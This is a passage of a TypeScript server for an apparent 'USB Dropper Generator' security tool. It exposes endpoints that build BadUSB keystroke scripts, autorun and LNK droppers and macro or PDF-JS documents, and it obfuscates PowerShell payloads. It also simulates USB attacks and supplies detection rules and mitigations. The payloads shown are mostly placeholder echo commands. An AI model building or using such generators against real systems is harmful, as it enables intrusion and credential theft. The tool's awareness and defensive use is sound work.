+   754→This RTF file demonstrates the structure used in CVE-2017-11882 type exploits.
+   755→Actual exploits embed OLE objects with malformed structures.
+   756→}`;
+   757→}
+   758→
+   759→function generatePDFJSContent(customPayload?: string): string {
+   760→  const payload = customPayload || 'app.execShell("cmd", ["/c", "echo PDF JS executed"]);';
+   761→  
+   762→  return `%PDF-1.4
+   763→1 0 obj
+   764→<< /Type /Catalog /Pages 2 0 R >>
+   765→endobj
+   766→
+   767→2 0 obj
+   768→<< /Type /Pages /Kids [3 0 R] /Count 1 >>
+   769→endobj
+   770→
+   771→3 0 obj
+   772→<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
+   773→endobj
+   774→
+   775→% JavaScript action (would be embedded in actual PDF)
+   776→% ${payload}
+   777→
+   778→% Note: Modern PDF readers disable JS by default
+   779→% This is for educational demonstration only
+   780→xref
+   781→trailer
+   782→<< /Size 4 /Root 1 0 R >>
+   783→%%EOF
+   784→`;
+   785→}
+   786→
+   787→function convertToDuckyScript(req: DuckyScriptRequest): { script: string; lineCount: number; estimatedTime: string } {
+   788→  let script = '';
+   789→  
+   790→  if (req.defaultDelay && req.defaultDelay > 0) {
+   791→    script += `DEFAULT_DELAY ${req.defaultDelay}\n`;
+   792→  }
+   793→
+   794→  for (const cmd of req.commands) {
+   795→    // Parse and convert commands to proper Ducky Script syntax
+   796→    const upperCmd = cmd.toUpperCase().trim();
+   797→    
+   798→    if (upperCmd.startsWith('DELAY ')) {
+   799→      script += `${upperCmd}\n`;
+   800→    } else if (upperCmd.startsWith('STRING ') || upperCmd.startsWith('string ')) {
+   801→      script += `${cmd}\n`;
+   802→    } else if (['ENTER', 'CTRL-SHIFT-ENTER', 'DELETE', 'ESC', 'HOME', 'END', 'PAGEUP', 'PAGEDOWN', 'UP', 'DOWN', 'LEFT', 'RIGHT', 'TAB', 'SPACE', 'PRINTSCREEN', 'PAUSE', 'BREAK', 'INSERT', 'F1-F12'].some(k => upperCmd === k || upperCmd.startsWith(k + ' '))) {
+   803→      script += `${upperCmd}\n`;
+   804→    } else if (upperCmd.startsWith('GUI ') || upperCmd.startsWith('CTRL') || upperCmd.startsWith('ALT') || upperCmd.startsWith('SHIFT')) {
+   805→      script += `${upperCmd}\n`;
+   806→    } else {
+   807→      // Treat as STRING if no prefix
+   808→      script += `STRING ${cmd}\n`;
+   809→    }
+   810→  }
+   811→
+   812→  // Calculate estimated execution time
+   813→  const delays = script.match(/DELAY (\d+)/g) || [];
+   814→  const totalDelayMs = delays.reduce((sum, d) => sum + parseInt(d.match(/\d+/)?.[0] || '0'), 0);
+   815→  const stringLines = (script.match(/^STRING/gm) || []).length;
+   816→  const estimatedSeconds = Math.ceil((totalDelayMs + stringLines * 50) / 1000);
+   817→
+   818→  return {
+   819→    script,
+   820→    lineCount: script.split('\n').filter(l => l.trim()).length,
+   821→    estimatedTime: `${estimatedSeconds}s (~${Math.ceil(estimatedSeconds / 60)} min with safety margins)`
+   822→  };
+   823→}
+   824→
+   825→// ============================================================================
+   826→// SIMULATION ENGINE
+   827→// ============================================================================
+   828→
+   829→function simulateAttack(req: SimulationRequest): {
+   830→  timeline: Array<{ phase: string; time: string; action: string; detectionChance: string }>;
+   831→  successProbability: number;
+   832→  riskScore: number;
+   833→  recommendations: string[];
+   834→} {
+   835→  const vector = attackVectors.find(v => v.id === req.attackVector) || attackVectors[0];
+   836→  const timeline: Array<{ phase: string; time: string; action: string; detectionChance: string }> = [];
+   837→  
+   838→  // Base probabilities based on environment
+   839→  const envModifiers: Record<string, { detectionBonus: number; successPenalty: number }> = {
+   840→    corporate: { detectionBonus: 25, successPenalty: 20 },
+   841→    home: { detectionBonus: -10, successPenalty: 0 },
+   842→    public_kiosk: { detectionBonus: -20, successPenalty: -10 },
+   843→    air_gapped: { detectionBonus: -15, successPenalty: 30 }
+   844→  };
+   845→
+   846→  const privModifiers: Record<string, { detectionBonus: number; successPenalty: number }> = {
+   847→    admin: { detectionBonus: -5, successPenalty: -15 },
+   848→    user: { detectionBonus: 0, successPenalty: 0 },
+   849→    guest: { detectionBonus: 10, successPenalty: 25 }
+   850→  };
+   851→
+   852→  const envMod = envModifiers[req.targetEnvironment] || envModifiers.corporate;
+   853→  const privMod = privModifiers[req.userPrivileges] || privModifiers.user;
+   854→  
+   855→  // EP impact
+   856→  const epImpact = req.endpointProtection.length * 8;
+   857→
+   858→  // Build attack timeline based on vector type
+   859→  const baseDetection = parseInt(vector.detectionRate.split('-')[0]) || 50;
+   860→  
+   861→  switch (req.attackVector) {
+   862→    case 'badusb':
+   863→      timeline.push(
+   864→        { phase: 'Initial Access', time: 'T+0s', action: 'USB device inserted into target system', detectionChance: '5%' },
+   865→        { phase: 'Enumeration', time: 'T+2s', action: 'Device enumerates as HID keyboard', detectionChance: '10%' },
+   866→        { phase: 'Payload Delivery', time: 'T+3-10s', action: 'Keystroke injection begins', detectionChance: '20%' },
+   867→        { phase: 'Execution', time: 'T+10-15s', action: 'Command executed via Run dialog/Terminal', detectionChance: baseDetection + '%' },
+   868→        { phase: 'Post-Exploitation', time: 'T+15s+', action: 'Payload establishes persistence/callback', detectionChance: (baseDetection + 15) + '%' }
+   869→      );
+   870→      break;
+   871→
+   872→    case 'autorun':
+   873→      timeline.push(
+   874→        { phase: 'Delivery', time: 'T+0s', action: 'USB drive inserted with malicious autorun.inf', detectionChance: '5%' },
+   875→        { phase: 'Trigger', time: 'T+1-3s', action: 'OS reads autorun configuration', detectionChance: '30%' },
+   876→        { phase: 'Execution', time: 'T+3-5s', action: 'Payload launches from USB path', detectionChance: baseDetection + '%' },
+   877→        { phase: 'Callback', time: 'T+5-10s', action: 'Malware connects to C2 server', detectionChance: (baseDetection + 20) + '%' }
+   878→      );
+   879→      break;
+   880→
+   881→    case 'lnk_attack':
+   882→      timeline.push(
+   883→        { phase: 'Delivery', time: 'T+0s', action: 'User receives/samples USB drive', detectionChance: '0%' },
+   884→        { phase: 'Curiosity', time: 'Variable', action: 'User browses drive contents', detectionChance: '0%' },
+   885→        { phase: 'Engagement', time: 'Variable', action: 'User clicks on enticing LNK file', detectionChance: '15%' },
+   886→        { phase: 'Execution', time: 'T+0s', action: 'Hidden command executes', detectionChance: baseDetection + '%' },
+   887→        { phase: 'Payload', time: 'T+1-5s', action: 'Secondary payload downloaded/executed', detectionChance: (baseDetection + 10) + '%' }
+   888→      );
+   889→      break;
+   890→
+   891→    case 'copy_paste_leakage':
+   892→      timeline.push(
+   893→        { phase: 'Preparation', time: 'T-Varies', action: 'Attacker prepares automated exfil script', detectionChance: '5%' },
+   894→        { phase: 'Insertion', time: 'T+0s', action: 'USB drive inserted into target machine', detectionChance: '10%' },
+   895→        { phase: 'Discovery', time: 'T+1-2s', action: 'Script identifies valuable file locations', detectionChance: '15%' },
+   896→        { phase: 'Exfiltration', time: 'T+5-60s', action: 'Files copied to USB drive', detectionChance: baseDetection + '%' },
+   897→        { phase: 'Removal', time: 'T+Variable', action: 'USB drive removed with stolen data', detectionChance: '20%' }
+   898→      );
+   899→      break;
+   900→
+   901→    default:
+   902→      timeline.push(
+   903→        { phase: 'Initial Access', time: 'T+0s', action: 'Attack initiated via USB vector', detectionChance: '10%' },
+   904→        { phase: 'Execution', time: 'T+5s', action: 'Payload executes on target', detectionChance: baseDetection + '%' },
+   905→        { phase: 'Objective', time: 'T+10s+', action: 'Attack objective achieved', detectionChance: (baseDetection + 10) + '%' }
+   906→      );
+   907→  }
+   908→
+   909→  // Calculate adjusted probability
+   910→  const adjustedDetection = Math.min(95, Math.max(5, baseDetection + envMod.detectionBonus + privMod.detectionBonus + epImpact));
+   911→  const successProbability = Math.max(5, 100 - adjustedDetection - envMod.successPenalty - privMod.successPenalty);
+   912→
+   913→  // Generate recommendations
+   914→  const recommendations: string[] = [];
+   915→  
+   916→  if (!req.environmentFactors?.usbPortRestrictions) {
+   917→    recommendations.push('Implement USB port restrictions or disable unused ports');
+   918→  }
+   919→  if (!req.endpointProtection.includes('EDR')) {
+   920→    recommendations.push('Deploy Endpoint Detection and Response (EDR) solution');
+   921→  }
+   922→  if (!req.endpointProtection.includes('ApplicationWhitelisting')) {
+   923→    recommendations.push('Implement application whitelisting (AppLocker/WDAC)');
+   924→  }
+   925→  if (req.userPrivileges !== 'admin') {
+   926→    recommendations.push('Enforce least privilege - users should not have local admin rights');
+   927→  }
+   928→  recommendations.push('Conduct regular security awareness training on USB risks');
+   929→  recommendations.push('Enable comprehensive audit logging for USB device connections');
+   930→
+   931→  return {
+   932→    timeline,
+   933→    successProbability,
+   934→    riskScore: calculateRiskScore(successProbability, vector.difficulty),
+   935→    recommendations
+   936→  };
+   937→}
+   938→
+   939→function calculateRiskScore(successProb: number, difficulty: string): number {
+   940→  const difficultyMultiplier: Record<string, number> = {
+   941→    'Low': 1.2,
+   942→    'Medium': 1.0,
+   943→    'High': 0.85,
+   944→    'Very High': 0.7
+   945→  };
+   946→  
+   947→  return Math.round(successProb * (difficultyMultiplier[difficulty] || 1));
+   948→}
+   949→
+   950→// ============================================================================
+   951→// RISK ASSESSMENT
+   952→// ============================================================================
+   953→
+   954→function assessRisk(req: RiskAssessmentRequest): {
+   955→  overallRisk: 'Critical' | 'High' | 'Medium' | 'Low';
+   956→  riskScore: number;
+   957→  factors: Array<{ factor: string; status: boolean; impact: string; recommendation: string }>;
+   958→  mitigations: string[];
+   959→} {
+   960→  const factors: Array<{ factor: string; status: boolean; impact: string; recommendation: string }> = [];
+   961→  let score = 50; // Base risk score
+   962→
+   963→  // Evaluate each environmental factor
+   964→  const checks = [
+   965→    {
+   966→      factor: 'USB Port Restrictions',
+   967→      status: req.environmentFactors.usbPortRestrictions,
+   968→      positiveImpact: '-20 points (significant reduction)',
+   969→      negativeImpact: '+25 points (major vulnerability)',
+   970→      recommendation: 'Implement Group Policy to restrict USB storage devices'
+   971→    },
+   972→    {
+   973→      factor: 'Endpoint Protection',
+   974→      status: req.environmentFactors.endpointProtection,
+   975→      positiveImpact: '-15 points (good coverage)',
+   976→      negativeImpact: '+30 points (no visibility)',
+   977→      recommendation: 'Deploy EDR with USB device monitoring capabilities'
+   978→    },
+   979→    {
+   980→      factor: 'Security Awareness Training',
+   981→      status: req.environmentFactors.userAwarenessTraining,
+   982→      positiveImpact: '-10 points (human firewall)',
+   983→      negativeImpact: '+15 points (users are targets)',
+   984→      recommendation: 'Mandatory annual security training including USB threat module'
+   985→    },
+   986→    {
+   987→      factor: 'Network Segmentation',
+   988→      status: req.environmentFactors.networkSegmentation,
+   989→      positiveImpact: '-10 points (limits lateral movement)',
+   990→      negativeImpact: '+15 points (flat network)',
+   991→      recommendation: 'Segment networks to limit USB-originated breach blast radius'
+   992→    },
+   993→    {
+   994→      factor: 'Device Encryption',
+   995→      status: req.environmentFactors.deviceEncryption,
+   996→      positiveImpact: '-5 points (protects data at rest)',
+   997→      negativeImpact: '+10 points (data easily accessible)',
+   998→      recommendation: 'Enforce BitLocker/FileVault on all endpoints'
+   999→    }
+  1000→  ];
+  1001→
+  1002→  for (const check of checks) {
+  1003→    factors.push({
+  1004→      factor: check.factor,
+  1005→      status: check.status,
+  1006→      impact: check.status ? check.positiveImpact : check.negativeImpact,
+  1007→      recommendation: check.recommendation
+  1008→    });
+  1009→
+  1010→    if (check.status) {
+  1011→      score -= parseInt(check.positiveImpact);
+  1012→    } else {
+  1013→      score += parseInt(check.negativeImpact);
+  1014→    }
+  1015→  }
+  1016→
+  1017→  // Attacker skill modifier
+  1018→  const skillModifier: Record<string, number> = {
+  1019→    'novice': -15,
+  1020→    'intermediate': 0,
+  1021→    'advanced': 15,
+  1022→    'expert': 25
+  1023→  };
+  1024→  score += skillModifier[req.attackerSkillLevel] || 0;
+  1025→
+  1026→  // Vector-specific adjustments
+  1027→  const vectorRisk: Record<string, number> = {
+  1028→    'badusb': 10,
+  1029→    'autorun': 5,
+  1030→    'uac_bypass': 15,
+  1031→    'firmware_reprogramming': 20,
+  1032→    'charging_station': 10,
+  1033→    'copy_paste_leakage': 5,
+  1034→    'lnk_attack': 8,
+  1035→    'scf_attack': 12
+  1036→  };
+  1037→  score += vectorRisk[req.vectorType] || 0;
+  1038→
+  1039→  // Clamp score
+  1040→  score = Math.max(0, Math.min(100, score));
+  1041→
+  1042→  // Determine risk level
+  1043→  let overallRisk: 'Critical' | 'High' | 'Medium' | 'Low';
+  1044→  if (score >= 75) overallRisk = 'Critical';
+  1045→  else if (score >= 55) overallRisk = 'High';
+  1046→  else if (score >= 35) overallRisk = 'Medium';
+  1047→  else overallRisk = 'Low';
+  1048→
+  1049→  // Generate mitigations
+  1050→  const mitigations = factors
+  1051→    .filter(f => !f.status)
+  1052→    .map(f => f.recommendation);
+  1053→  
+  1054→  mitigations.push(
+  1055→    'Implement USB device allowlisting with approved device database',
+  1056→    'Deploy Data Loss Prevention (DLP) for removable media',
+  1057→    'Consider hardware-based USB port locks for high-security areas',
+  1058→    'Establish incident response procedures for USB-related security events'
+  1059→  );
+  1060→
+  1061→  return {
+  1062→    overallRisk,
+  1063→    riskScore: score,
+  1064→    factors,
+  1065→    mitigations: [...new Set(mitigations)]
+  1066→  };
+  1067→}
+  1068→
+  1069→// ============================================================================
+  1070→// UTILITY FUNCTIONS
+  1071→// ============================================================================
+  1072→
+  1073→function obfuscatePayload(payload: string): string {
+  1074→  // Simple obfuscation for educational purposes
+  1075→  // Real attackers use more sophisticated methods
+  1076→  
+  1077→  // Method 1: Variable substitution
+  1078→  let obfuscated = payload
+  1079→    .replace(/powershell/gi, 'pOwErShElL')
+  1080→    .replace(/New-Object/gi, 'NeW-oBjEcT')
+  1081→    .replace(/Net.WebClient/gi, 'NeT.WeBlIeNt');
+  1082→  
+  1083→  // Method 2: Add junk whitespace (simulated)
+  1084→  // In reality, this would be done differently
+  1085→  
+  1086→  return obfuscated;
+  1087→}
+  1088→
+  1089→function generateExplanation(vectorType: string, subType: string): string {
+  1090→  const explanations: Record<string, Record<string, string>> = {
+  1091→    badusb: {
+  1092→      powershell: 'This payload opens Run dialog (Win+R), types a PowerShell command, and presses Enter. The command can download additional payloads, establish reverse shells, or execute arbitrary code.',
+  1093→      cmd: 'Opens Command Prompt and executes the specified command. Useful for simple tasks or as a first-stage payload.',
+  1094→      download_execute: 'Downloads and executes a PowerShell script from a remote URL. Commonly used to fetch stage 2 payloads.',
+  1095→      reverse_shell: 'Establishes an outbound connection to attacker-controlled listener, providing interactive shell access.',
+  1096→      credential_harvest: 'Displays a fake Windows credential dialog, capturing entered username/password.'
+  1097→    },
+  1098→    autorun: {
+  1099→      inf: 'Traditional autorun.inf file. Modern Windows systems ignore these by default, but legacy/embedded systems may still process them.',
+  1100→      scf: 'Windows Shortcut file that triggers NTLM authentication to attacker-controlled server when Explorer renders the icon.',
+  1101→      lnk: 'Creates a malicious shortcut file. When double-clicked, executes hidden command instead of appearing target.',
+  1102→      hta: 'HTML Application file that executes VBScript/JavaScript with local system privileges.',
+  1103→      js: 'JavaScript file executed by WScript engine, commonly used for initial access.'
+  1104→    },
+  1105→    document: {
+  1106→      word_macro: 'VBA macro embedded in Word document. Triggers on document open event.',
+  1107→      excel_macro: 'VBA macro in Excel workbook. Executes on workbook open.',
+  1108→      ppt_macro: 'PowerPoint macro triggering on slideshow start.',
+  1109→      rtf_exploit: 'Rich Text Format exploiting Equation Editor or similar vulnerabilities.',
+  1110→      pdf_js: 'PDF with embedded JavaScript. Most readers disable JS by default now.'
+  1111→    }
+  1112→  };
+  1113→
+  1114→  return explanations[vectorType]?.[subType] || 'Educational payload for security awareness training.';
+  1115→}
+  1116→
+  1117→// ============================================================================
+  1118→// HTTP SERVER
+  1119→// ============================================================================
+  1120→
+  1121→const server = Bun.serve({
+  1122→  port: PORT,
+  1123→  async fetch(request: Request): Promise<Response> {
+  1124→    const url = new URL(request.url);
+  1125→    const path = url.pathname;
+  1126→    const method = request.method;
+  1127→
+  1128→    // CORS headers
+  1129→    const corsHeaders = {
+  1130→      'Access-Control-Allow-Origin': '*',
+  1131→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1132→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1133→      'Content-Type': 'application/json'
+  1134→    };
+  1135→
+  1136→    // Handle preflight
+  1137→    if (method === 'OPTIONS') {
+  1138→      return new Response(null, { headers: corsHeaders });
+  1139→    }
+  1140→
+  1141→    try {
+  1142→      // ====================================================================
+  1143→      // HEALTH CHECK
+  1144→      // ====================================================================
+  1145→      if (path === '/api/health' && method === 'GET') {
+  1146→        return Response.json({
+  1147→          status: 'healthy',
+  1148→          service: 'USB Dropper Generator',
+  1149→          version: '1.0.0',
+  1150→          timestamp: new Date().toISOString(),
+  1151→          uptime: process.uptime(),
+  1152→          port: PORT,
+  1153→          endpoints: [
+  1154→            'POST /api/generate/badusb',
+  1155→            'POST /api/generate/autorun',
+  1156→            'POST /api/generate/lnk',
+  1157→            'POST /api/generate/document',
+  1158→            'POST /api/generate/ducky',
+  1159→            'POST /api/simulate/attack',
+  1160→            'POST /api/detect/rules',
+  1161→            'GET /api/vectors/list',
+  1162→            'GET /api/templates/library',
+  1163→            'POST /api/assess/risk',
+  1164→            'GET /api/reports/summary'
+  1165→          ]
+  1166→        }, { headers: corsHeaders });
+  1167→      }
+  1168→
+  1169→      // ====================================================================
+  1170→      // BADUSB PAYLOAD GENERATION
+  1171→      // ====================================================================
+  1172→      if (path === '/api/generate/badusb' && method === 'POST') {
+  1173→        const body = await request.json() as BadUSBRequest;
+  1174→        const result = generateBadUSBPayload(body);
+  1175→        
+  1176→        return Response.json({
+  1177→          success: true,
+  1178→          vector: 'BadUSB',
+  1179→          ...result,
+  1180→          warnings: [
+  1181→            'For educational/security audit purposes only',
+  1182→            'BadUSB requires specialized hardware (Teensy, Rubber Ducky)',
+  1183→            'Modern systems may have partial mitigations'
+  1184→          ]
+  1185→        }, { headers: corsHeaders });
+  1186→      }
+  1187→
+  1188→      // ====================================================================
+  1189→      // AUTORUN PAYLOAD GENERATION
+  1190→      // ====================================================================
+  1191→      if (path === '/api/generate/autorun' && method === 'POST') {
+  1192→        const body = await request.json() as AutorunRequest;
+  1193→        const result = generateAutorunPayload(body);
+  1194→        
+  1195→        return Response.json({
+  1196→          success: true,
+  1197→          vector: 'Autorun/Autoplay',
+  1198→          ...result,
+  1199→          warnings: [
+  1200→            'Autorun disabled by default in modern Windows',
+  1201→            'May still work on embedded/legacy systems',
+  1202→            'Often combined with social engineering'
+  1203→          ]
+  1204→        }, { headers: corsHeaders });
+  1205→      }
+  1206→
+  1207→      // ====================================================================
+  1208→      // LNK FILE GENERATION
+  1209→      // ====================================================================
+  1210→      if (path === '/api/generate/lnk' && method === 'POST') {
+  1211→        const body = await request.json() as LNKRequest;
+  1212→        const result = {
+  1213→          content: generateLNKContent(body),
+  1214→          filename: 'malicious.lnk',
+  1215→          explanation: generateExplanation('lnk_attack', 'lnk'),
+  1216→          binaryStructure: {
+  1217→            headerSize: 76,
+  1218→            linkFlags: ['HasLinkTargetIDList', 'HasLinkInfo', 'IsUnicode'],
+  1219→            target: body.targetPath,
+  1220→            arguments: body.arguments || '',
+  1221→            showCmd: body.showCmd === 'hidden' ? 0 : 1
+  1222→          }
+  1223→        };
+  1224→        
+  1225→        return Response.json({
+  1226→          success: true,
+  1227→          vector: 'Malicious LNK',
+  1228→          ...result,
+  1229→          warnings: [
+  1230→            'LNK files execute commands when double-clicked',
+  1231→            'Can be disguised with custom icons',
+  1232→            'Common phishing vector via email attachments'
+  1233→          ]
+  1234→        }, { headers: corsHeaders });
+  1235→      }
+  1236→
+  1237→      // ====================================================================
+  1238→      // DOCUMENT PAYLOAD GENERATION
+  1239→      // ====================================================================
+  1240→      if (path === '/api/generate/document' && method === 'POST') {
+  1241→        const body = await request.json() as DocumentRequest;
+  1242→        const result = generateDocumentPayload(body);
+  1243→        
+  1244→        return Response.json({
+  1245→          success: true,
+  1246→          vector: 'Malicious Document',
+  1247→          ...result,
+  1248→          warnings: [
+  1249→            'Macros must be enabled by victim',
+  1250→            'Default Office settings block unsigned macros',
+  1251→            'Requires social engineering to enable content'
+  1252→          ]
+  1253→        }, { headers: corsHeaders });
+  1254→      }
+  1255→
+  1256→      // ====================================================================
+  1257→      // DUCKY SCRIPT CONVERTER
+  1258→      // ====================================================================
+  1259→      if (path === '/api/generate/ducky' && method === 'POST') {
+  1260→        const body = await request.json() as DuckyScriptRequest;
+  1261→        const result = convertToDuckyScript(body);
+  1262→        
+  1263→        return Response.json({
+  1264→          success: true,
+  1265→          vector: 'Ducky Script (BadUSB)',
+  1266→          ...result,
+  1267→          compatibleDevices: [
+  1268→            'USB Rubber Ducky',
+  1269→            'Teensy',
+  1270→            'Digispark',
+  1271→            'Bash Bunny',
+  1272→            'KeyGrabber',
+  1273→            'Custom Arduino/HID devices'
+  1274→          ],
+  1275→          usageNotes: [
+  1276→            'Flash script to device using appropriate tool',
+  1277→            'Test in isolated VM environment first',
+  1278→            'DEFAULT_DELAY may need adjustment for target OS speed'
+  1279→          ]
+  1280→        }, { headers: corsHeaders });
+  1281→      }
+  1282→
+  1283→      // ====================================================================
+  1284→      // ATTACK SIMULATION
+  1285→      // ====================================================================
+  1286→      if (path === '/api/simulate/attack' && method === 'POST') {
+  1287→        const body = await request.json() as SimulationRequest;
+  1288→        
+  1289→        // Add missing field for compatibility
+  1290→        (body as any).environmentFactors = (body as any).environmentFactors || {};
+  1291→        
+  1292→        const result = simulateAttack(body);
+  1293→        
+  1294→        return Response.json({
+  1295→          success: true,
+  1296→          simulation: {
+  1297→            requestedVector: body.attackVector,
+  1298→            targetEnvironment: body.targetEnvironment,
+  1299→            userPrivileges: body.userPrivileges,
+  1300→            endpointProtection: body.endpointProtection,
+  1301→            ...result
+  1302→          },
+  1303→          timestamp: new Date().toISOString()
+  1304→        }, { headers: corsHeaders });
+  1305→      }
+  1306→
+  1307→      // ====================================================================
+  1308→      // DETECTION RULES
+  1309→      // ====================================================================
+  1310→      if (path === '/api/detect/rules' && method === 'POST') {
+  1311→        const body = await request.json().catch(() => ({}));
+  1312→        const filterVector = body?.vectorType;
+  1313→        const filterSeverity = body?.severity;
+  1314→        
+  1315→        let rules = [...detectionRules];
+  1316→        
+  1317→        if (filterVector) {
+  1318→          // Filter by relevance to vector type
+  1319→          const vectorMap: Record<string, string[]> = {
+  1320→            badusb: ['USB001', 'USB002', 'USB007'],
+  1321→            autorun: ['USB003', 'USB002'],
+  1322→            lnk_attack: ['USB004'],
+  1323→            document: ['USB010'],
+  1324→            scf_attack: ['USB006'],
+  1325→            copy_paste_leakage: ['USB005'],
+  1326→            uac_bypass: ['USB009'],
+  1327→            charging_station: ['USB008']
+  1328→          };
+  1329→          rules = rules.filter(r => (vectorMap[filterVector] || []).includes(r.ruleId));
+  1330→        }
+  1331→        
+  1332→        if (filterSeverity) {
+  1333→          rules = rules.filter(r => r.severity === filterSeverity);
+  1334→        }
+  1335→        
+  1336→        return Response.json({
+  1337→          success: true,
+  1338→          totalRules: rules.length,
+  1339→          rules,
+  1340→          implementationNotes: [
+  1341→            'Rules should be implemented in SIEM/SOAR solutions',
+  1342→            'Tune thresholds to reduce false positives in your environment',
+  1343→            'Combine multiple rules for higher confidence detection',
+  1344→            'Regular review recommended as threats evolve'
+  1345→          ]
+  1346→        }, { headers: corsHeaders });
+  1347→      }
+  1348→
+  1349→      // ====================================================================
+  1350→      // LIST ATTACK VECTORS
+  1351→      // ====================================================================
+  1352→      if (path === '/api/vectors/list' && method === 'GET') {
+  1353→        return Response.json({
+  1354→          success: true,
+  1355→          totalVectors: attackVectors.length,
+  1356→          vectors: attackVectors,
+  1357→          categories: [...new Set(attackVectors.map(v => v.category))]
+  1358→        }, { headers: corsHeaders });
+  1359→      }
+  1360→
+  1361→      // ====================================================================
+  1362→      // TEMPLATE LIBRARY
+  1363→      // ====================================================================
+  1364→      if (path === '/api/templates/library' && method === 'GET') {
+  1365→        const params = url.searchParams;
+  1366→        const category = params.get('category');
+  1367→        const platform = params.get('platform');
+  1368→        
+  1369→        let templates = [...payloadTemplates];
+  1370→        
+  1371→        if (category) {
+  1372→          templates = templates.filter(t => t.category.toLowerCase() === category.toLowerCase());
+  1373→        }
+  1374→        
+  1375→        if (platform) {
+  1376→          templates = templates.filter(t => t.platform.toLowerCase() === platform.toLowerCase());
+  1377→        }
+  1378→        
+  1379→        return Response.json({
+  1380→          success: true,
+  1381→          totalTemplates: templates.length,
+  1382→          templates,
+  1383→          categories: [...new Set(payloadTemplates.map(t => t.category))],
+  1384→          platforms: [...new Set(payloadTemplates.map(t => t.platform))],
+  1385→          languages: [...new Set(payloadTemplates.map(t => t.language))]
+  1386→        }, { headers: corsHeaders });
+  1387→      }
+  1388→
+  1389→      // ====================================================================
+  1390→      // RISK ASSESSMENT
+  1391→      // ====================================================================
+  1392→      if (path === '/api/assess/risk' && method === 'POST') {
+  1393→        const body = await request.json() as RiskAssessmentRequest;
+  1394→        const result = assessRisk(body);
+  1395→        
+  1396→        return Response.json({
+  1397→          success: true,
+  1398→          assessment: {
+  1399→            requestedAt: new Date().toISOString(),
+  1400→            ...result
+  1401→          },
+  1402→          disclaimers: [
+  1403→            'Risk scores are estimates for educational purposes',
+  1404→            'Actual risk varies based on specific environment configuration',
+  1405→            'Regular assessments recommended'
+  1406→          ]
+  1407→        }, { headers: corsHeaders });
+  1408→      }
+  1409→
+  1410→      // ====================================================================
+  1411→      // SUMMARY REPORT
+  1412→      // ====================================================================
+  1413→      if (path === '/api/reports/summary' && method === 'GET') {
+  1414→        return Response.json({
+  1415→          success: true,
+  1416→          report: {
+  1417→            title: 'USB Attack Vector Assessment Summary',
+  1418→            generatedAt: new Date().toISOString(),
+  1419→            serviceVersion: '1.0.0',
+  1420→            
+  1421→            overview: {
+  1422→              totalAttackVectors: attackVectors.length,
+  1423→              totalDetectionRules: detectionRules.length,
+  1424→              totalPayloadTemplates: payloadTemplates.length,
+  1425→              supportedPlatforms: ['Windows', 'macOS', 'Linux', 'Mobile']
+  1426→            },
+  1427→            
+  1428→            vectorsByDifficulty: {
+  1429→              Low: attackVectors.filter(v => v.difficulty === 'Low').length,
+  1430→              Medium: attackVectors.filter(v => v.difficulty === 'Medium').length,
+  1431→              High: attackVectors.filter(v => v.difficulty === 'High').length,
+  1432→              'Very High': attackVectors.filter(v => v.difficulty === 'Very High').length
+  1433→            },
+  1434→            
+  1435→            rulesBySeverity: {
+  1436→              Critical: detectionRules.filter(r => r.severity === 'critical').length,
+  1437→              High: detectionRules.filter(r => r.severity === 'high').length,
+  1438→              Medium: detectionRules.filter(r => r.severity === 'medium').length
+  1439→            },
+  1440→            
+  1441→            topThreats: attackVectors
+  1442→              .sort((a, b) => {
+  1443→                const aDet = parseInt(a.detectionRate.split('-')[0]);
+  1444→                const bDet = parseInt(b.detectionRate.split('-')[0]);
+  1445→                return aDet - bDet;
+  1446→              })
+  1447→              .slice(0, 5)
+  1448→              .map(v => ({ id: v.id, name: v.name, detectionRate: v.detectionRate })),
+  1449→            
+  1450→            keyRecommendations: [
+  1451→              'Implement USB device control policies',
+  1452→              'Deploy endpoint protection with USB monitoring',
+  1453→              'Conduct regular security awareness training',
+  1454→              'Enable comprehensive audit logging',
+  1455→              'Develop incident response procedures for USB threats'
+  1456→            ]
+  1457→          }
+  1458→        }, { headers: corsHeaders });
+  1459→      }
+  1460→
+  1461→      // ====================================================================
+  1462→      // 404 - NOT FOUND
+  1463→      // ====================================================================
+  1464→      return Response.json({
+  1465→        success: false,
+  1466→        error: 'Endpoint not found',
+  1467→        availableEndpoints: [
+  1468→          'GET /api/health',
+  1469→          'POST /api/generate/badusb',
+  1470→          'POST /api/generate/autorun',
+  1471→          'POST /api/generate/lnk',
+  1472→          'POST /api/generate/document',
+  1473→          'POST /api/generate/ducky',
+  1474→          'POST /api/simulate/attack',
+  1475→          'POST /api/detect/rules',
+  1476→          'GET /api/vectors/list',
+  1477→          'GET /api/templates/library',
+  1478→          'POST /api/assess/risk',
+  1479→          'GET /api/reports/summary'
+  1480→        ]
+  1481→      }, { status: 404, headers: corsHeaders });
+  1482→
+  1483→    } catch (error) {
+  1484→      console.error('Error processing request:', error);
+  1485→      return Response.json({
+  1486→        success: false,
+  1487→        error: 'Internal server error',
+  1488→        message: error instanceof Error ? error.message : 'Unknown error'
+  1489→      }, { status: 500, headers: corsHeaders });
+  1490→    }
+  1491→  }
+  1492→});
+  1493→
+  1494→console.log(`
+  1495→╔══════════════════════════════════════════════════════════════╗
+  1496→║         USB DROPPER GENERATOR - Attack Vector Simulator     ║
+  1497→║           SECURITI Enterprise Security Platform             ║
+  1498→╠══════════════════════════════════════════════════════════════╣
+  1499→║  Service running on: http://localhost:${PORT}                    ║
+  1500→║  Health Check: GET /api/health                              ║
+  1501→║                                                              ║
+  1502→║  ⚠️  EDUCATIONAL USE ONLY - Security Audit Tool             ║
+  1503→║  For authorized security testing and awareness training     ║
+  1504→╚══════════════════════════════════════════════════════════════╝
+  1505→`);
+  1506→
+  1507→console.log('Available API Endpoints:');
+  1508→console.log('  POST /api/generate/badusb   - Generate BadUSB payload');
+  1509→console.log('  POST /api/generate/autorun  - Create autorun payload');
+  1510→console.log('  POST /api/generate/lnk     - Generate malicious LNK');
+  1511→console.log('  POST /api/generate/document - Create malicious document');
+  1512→console.log('  POST /api/generate/ducky   - Convert to Ducky script');
+  1513→console.log('  POST /api/simulate/attack  - Simulate USB attack flow');
+  1514→console.log('  POST /api/detect/rules     - Get detection rules');
+  1515→console.log('  GET  /api/vectors/list     - List attack vectors');
+  1516→console.log('  GET  /api/templates/library - Payload template library');
+  1517→console.log('  POST /api/assess/risk      - Risk assessment calculator');
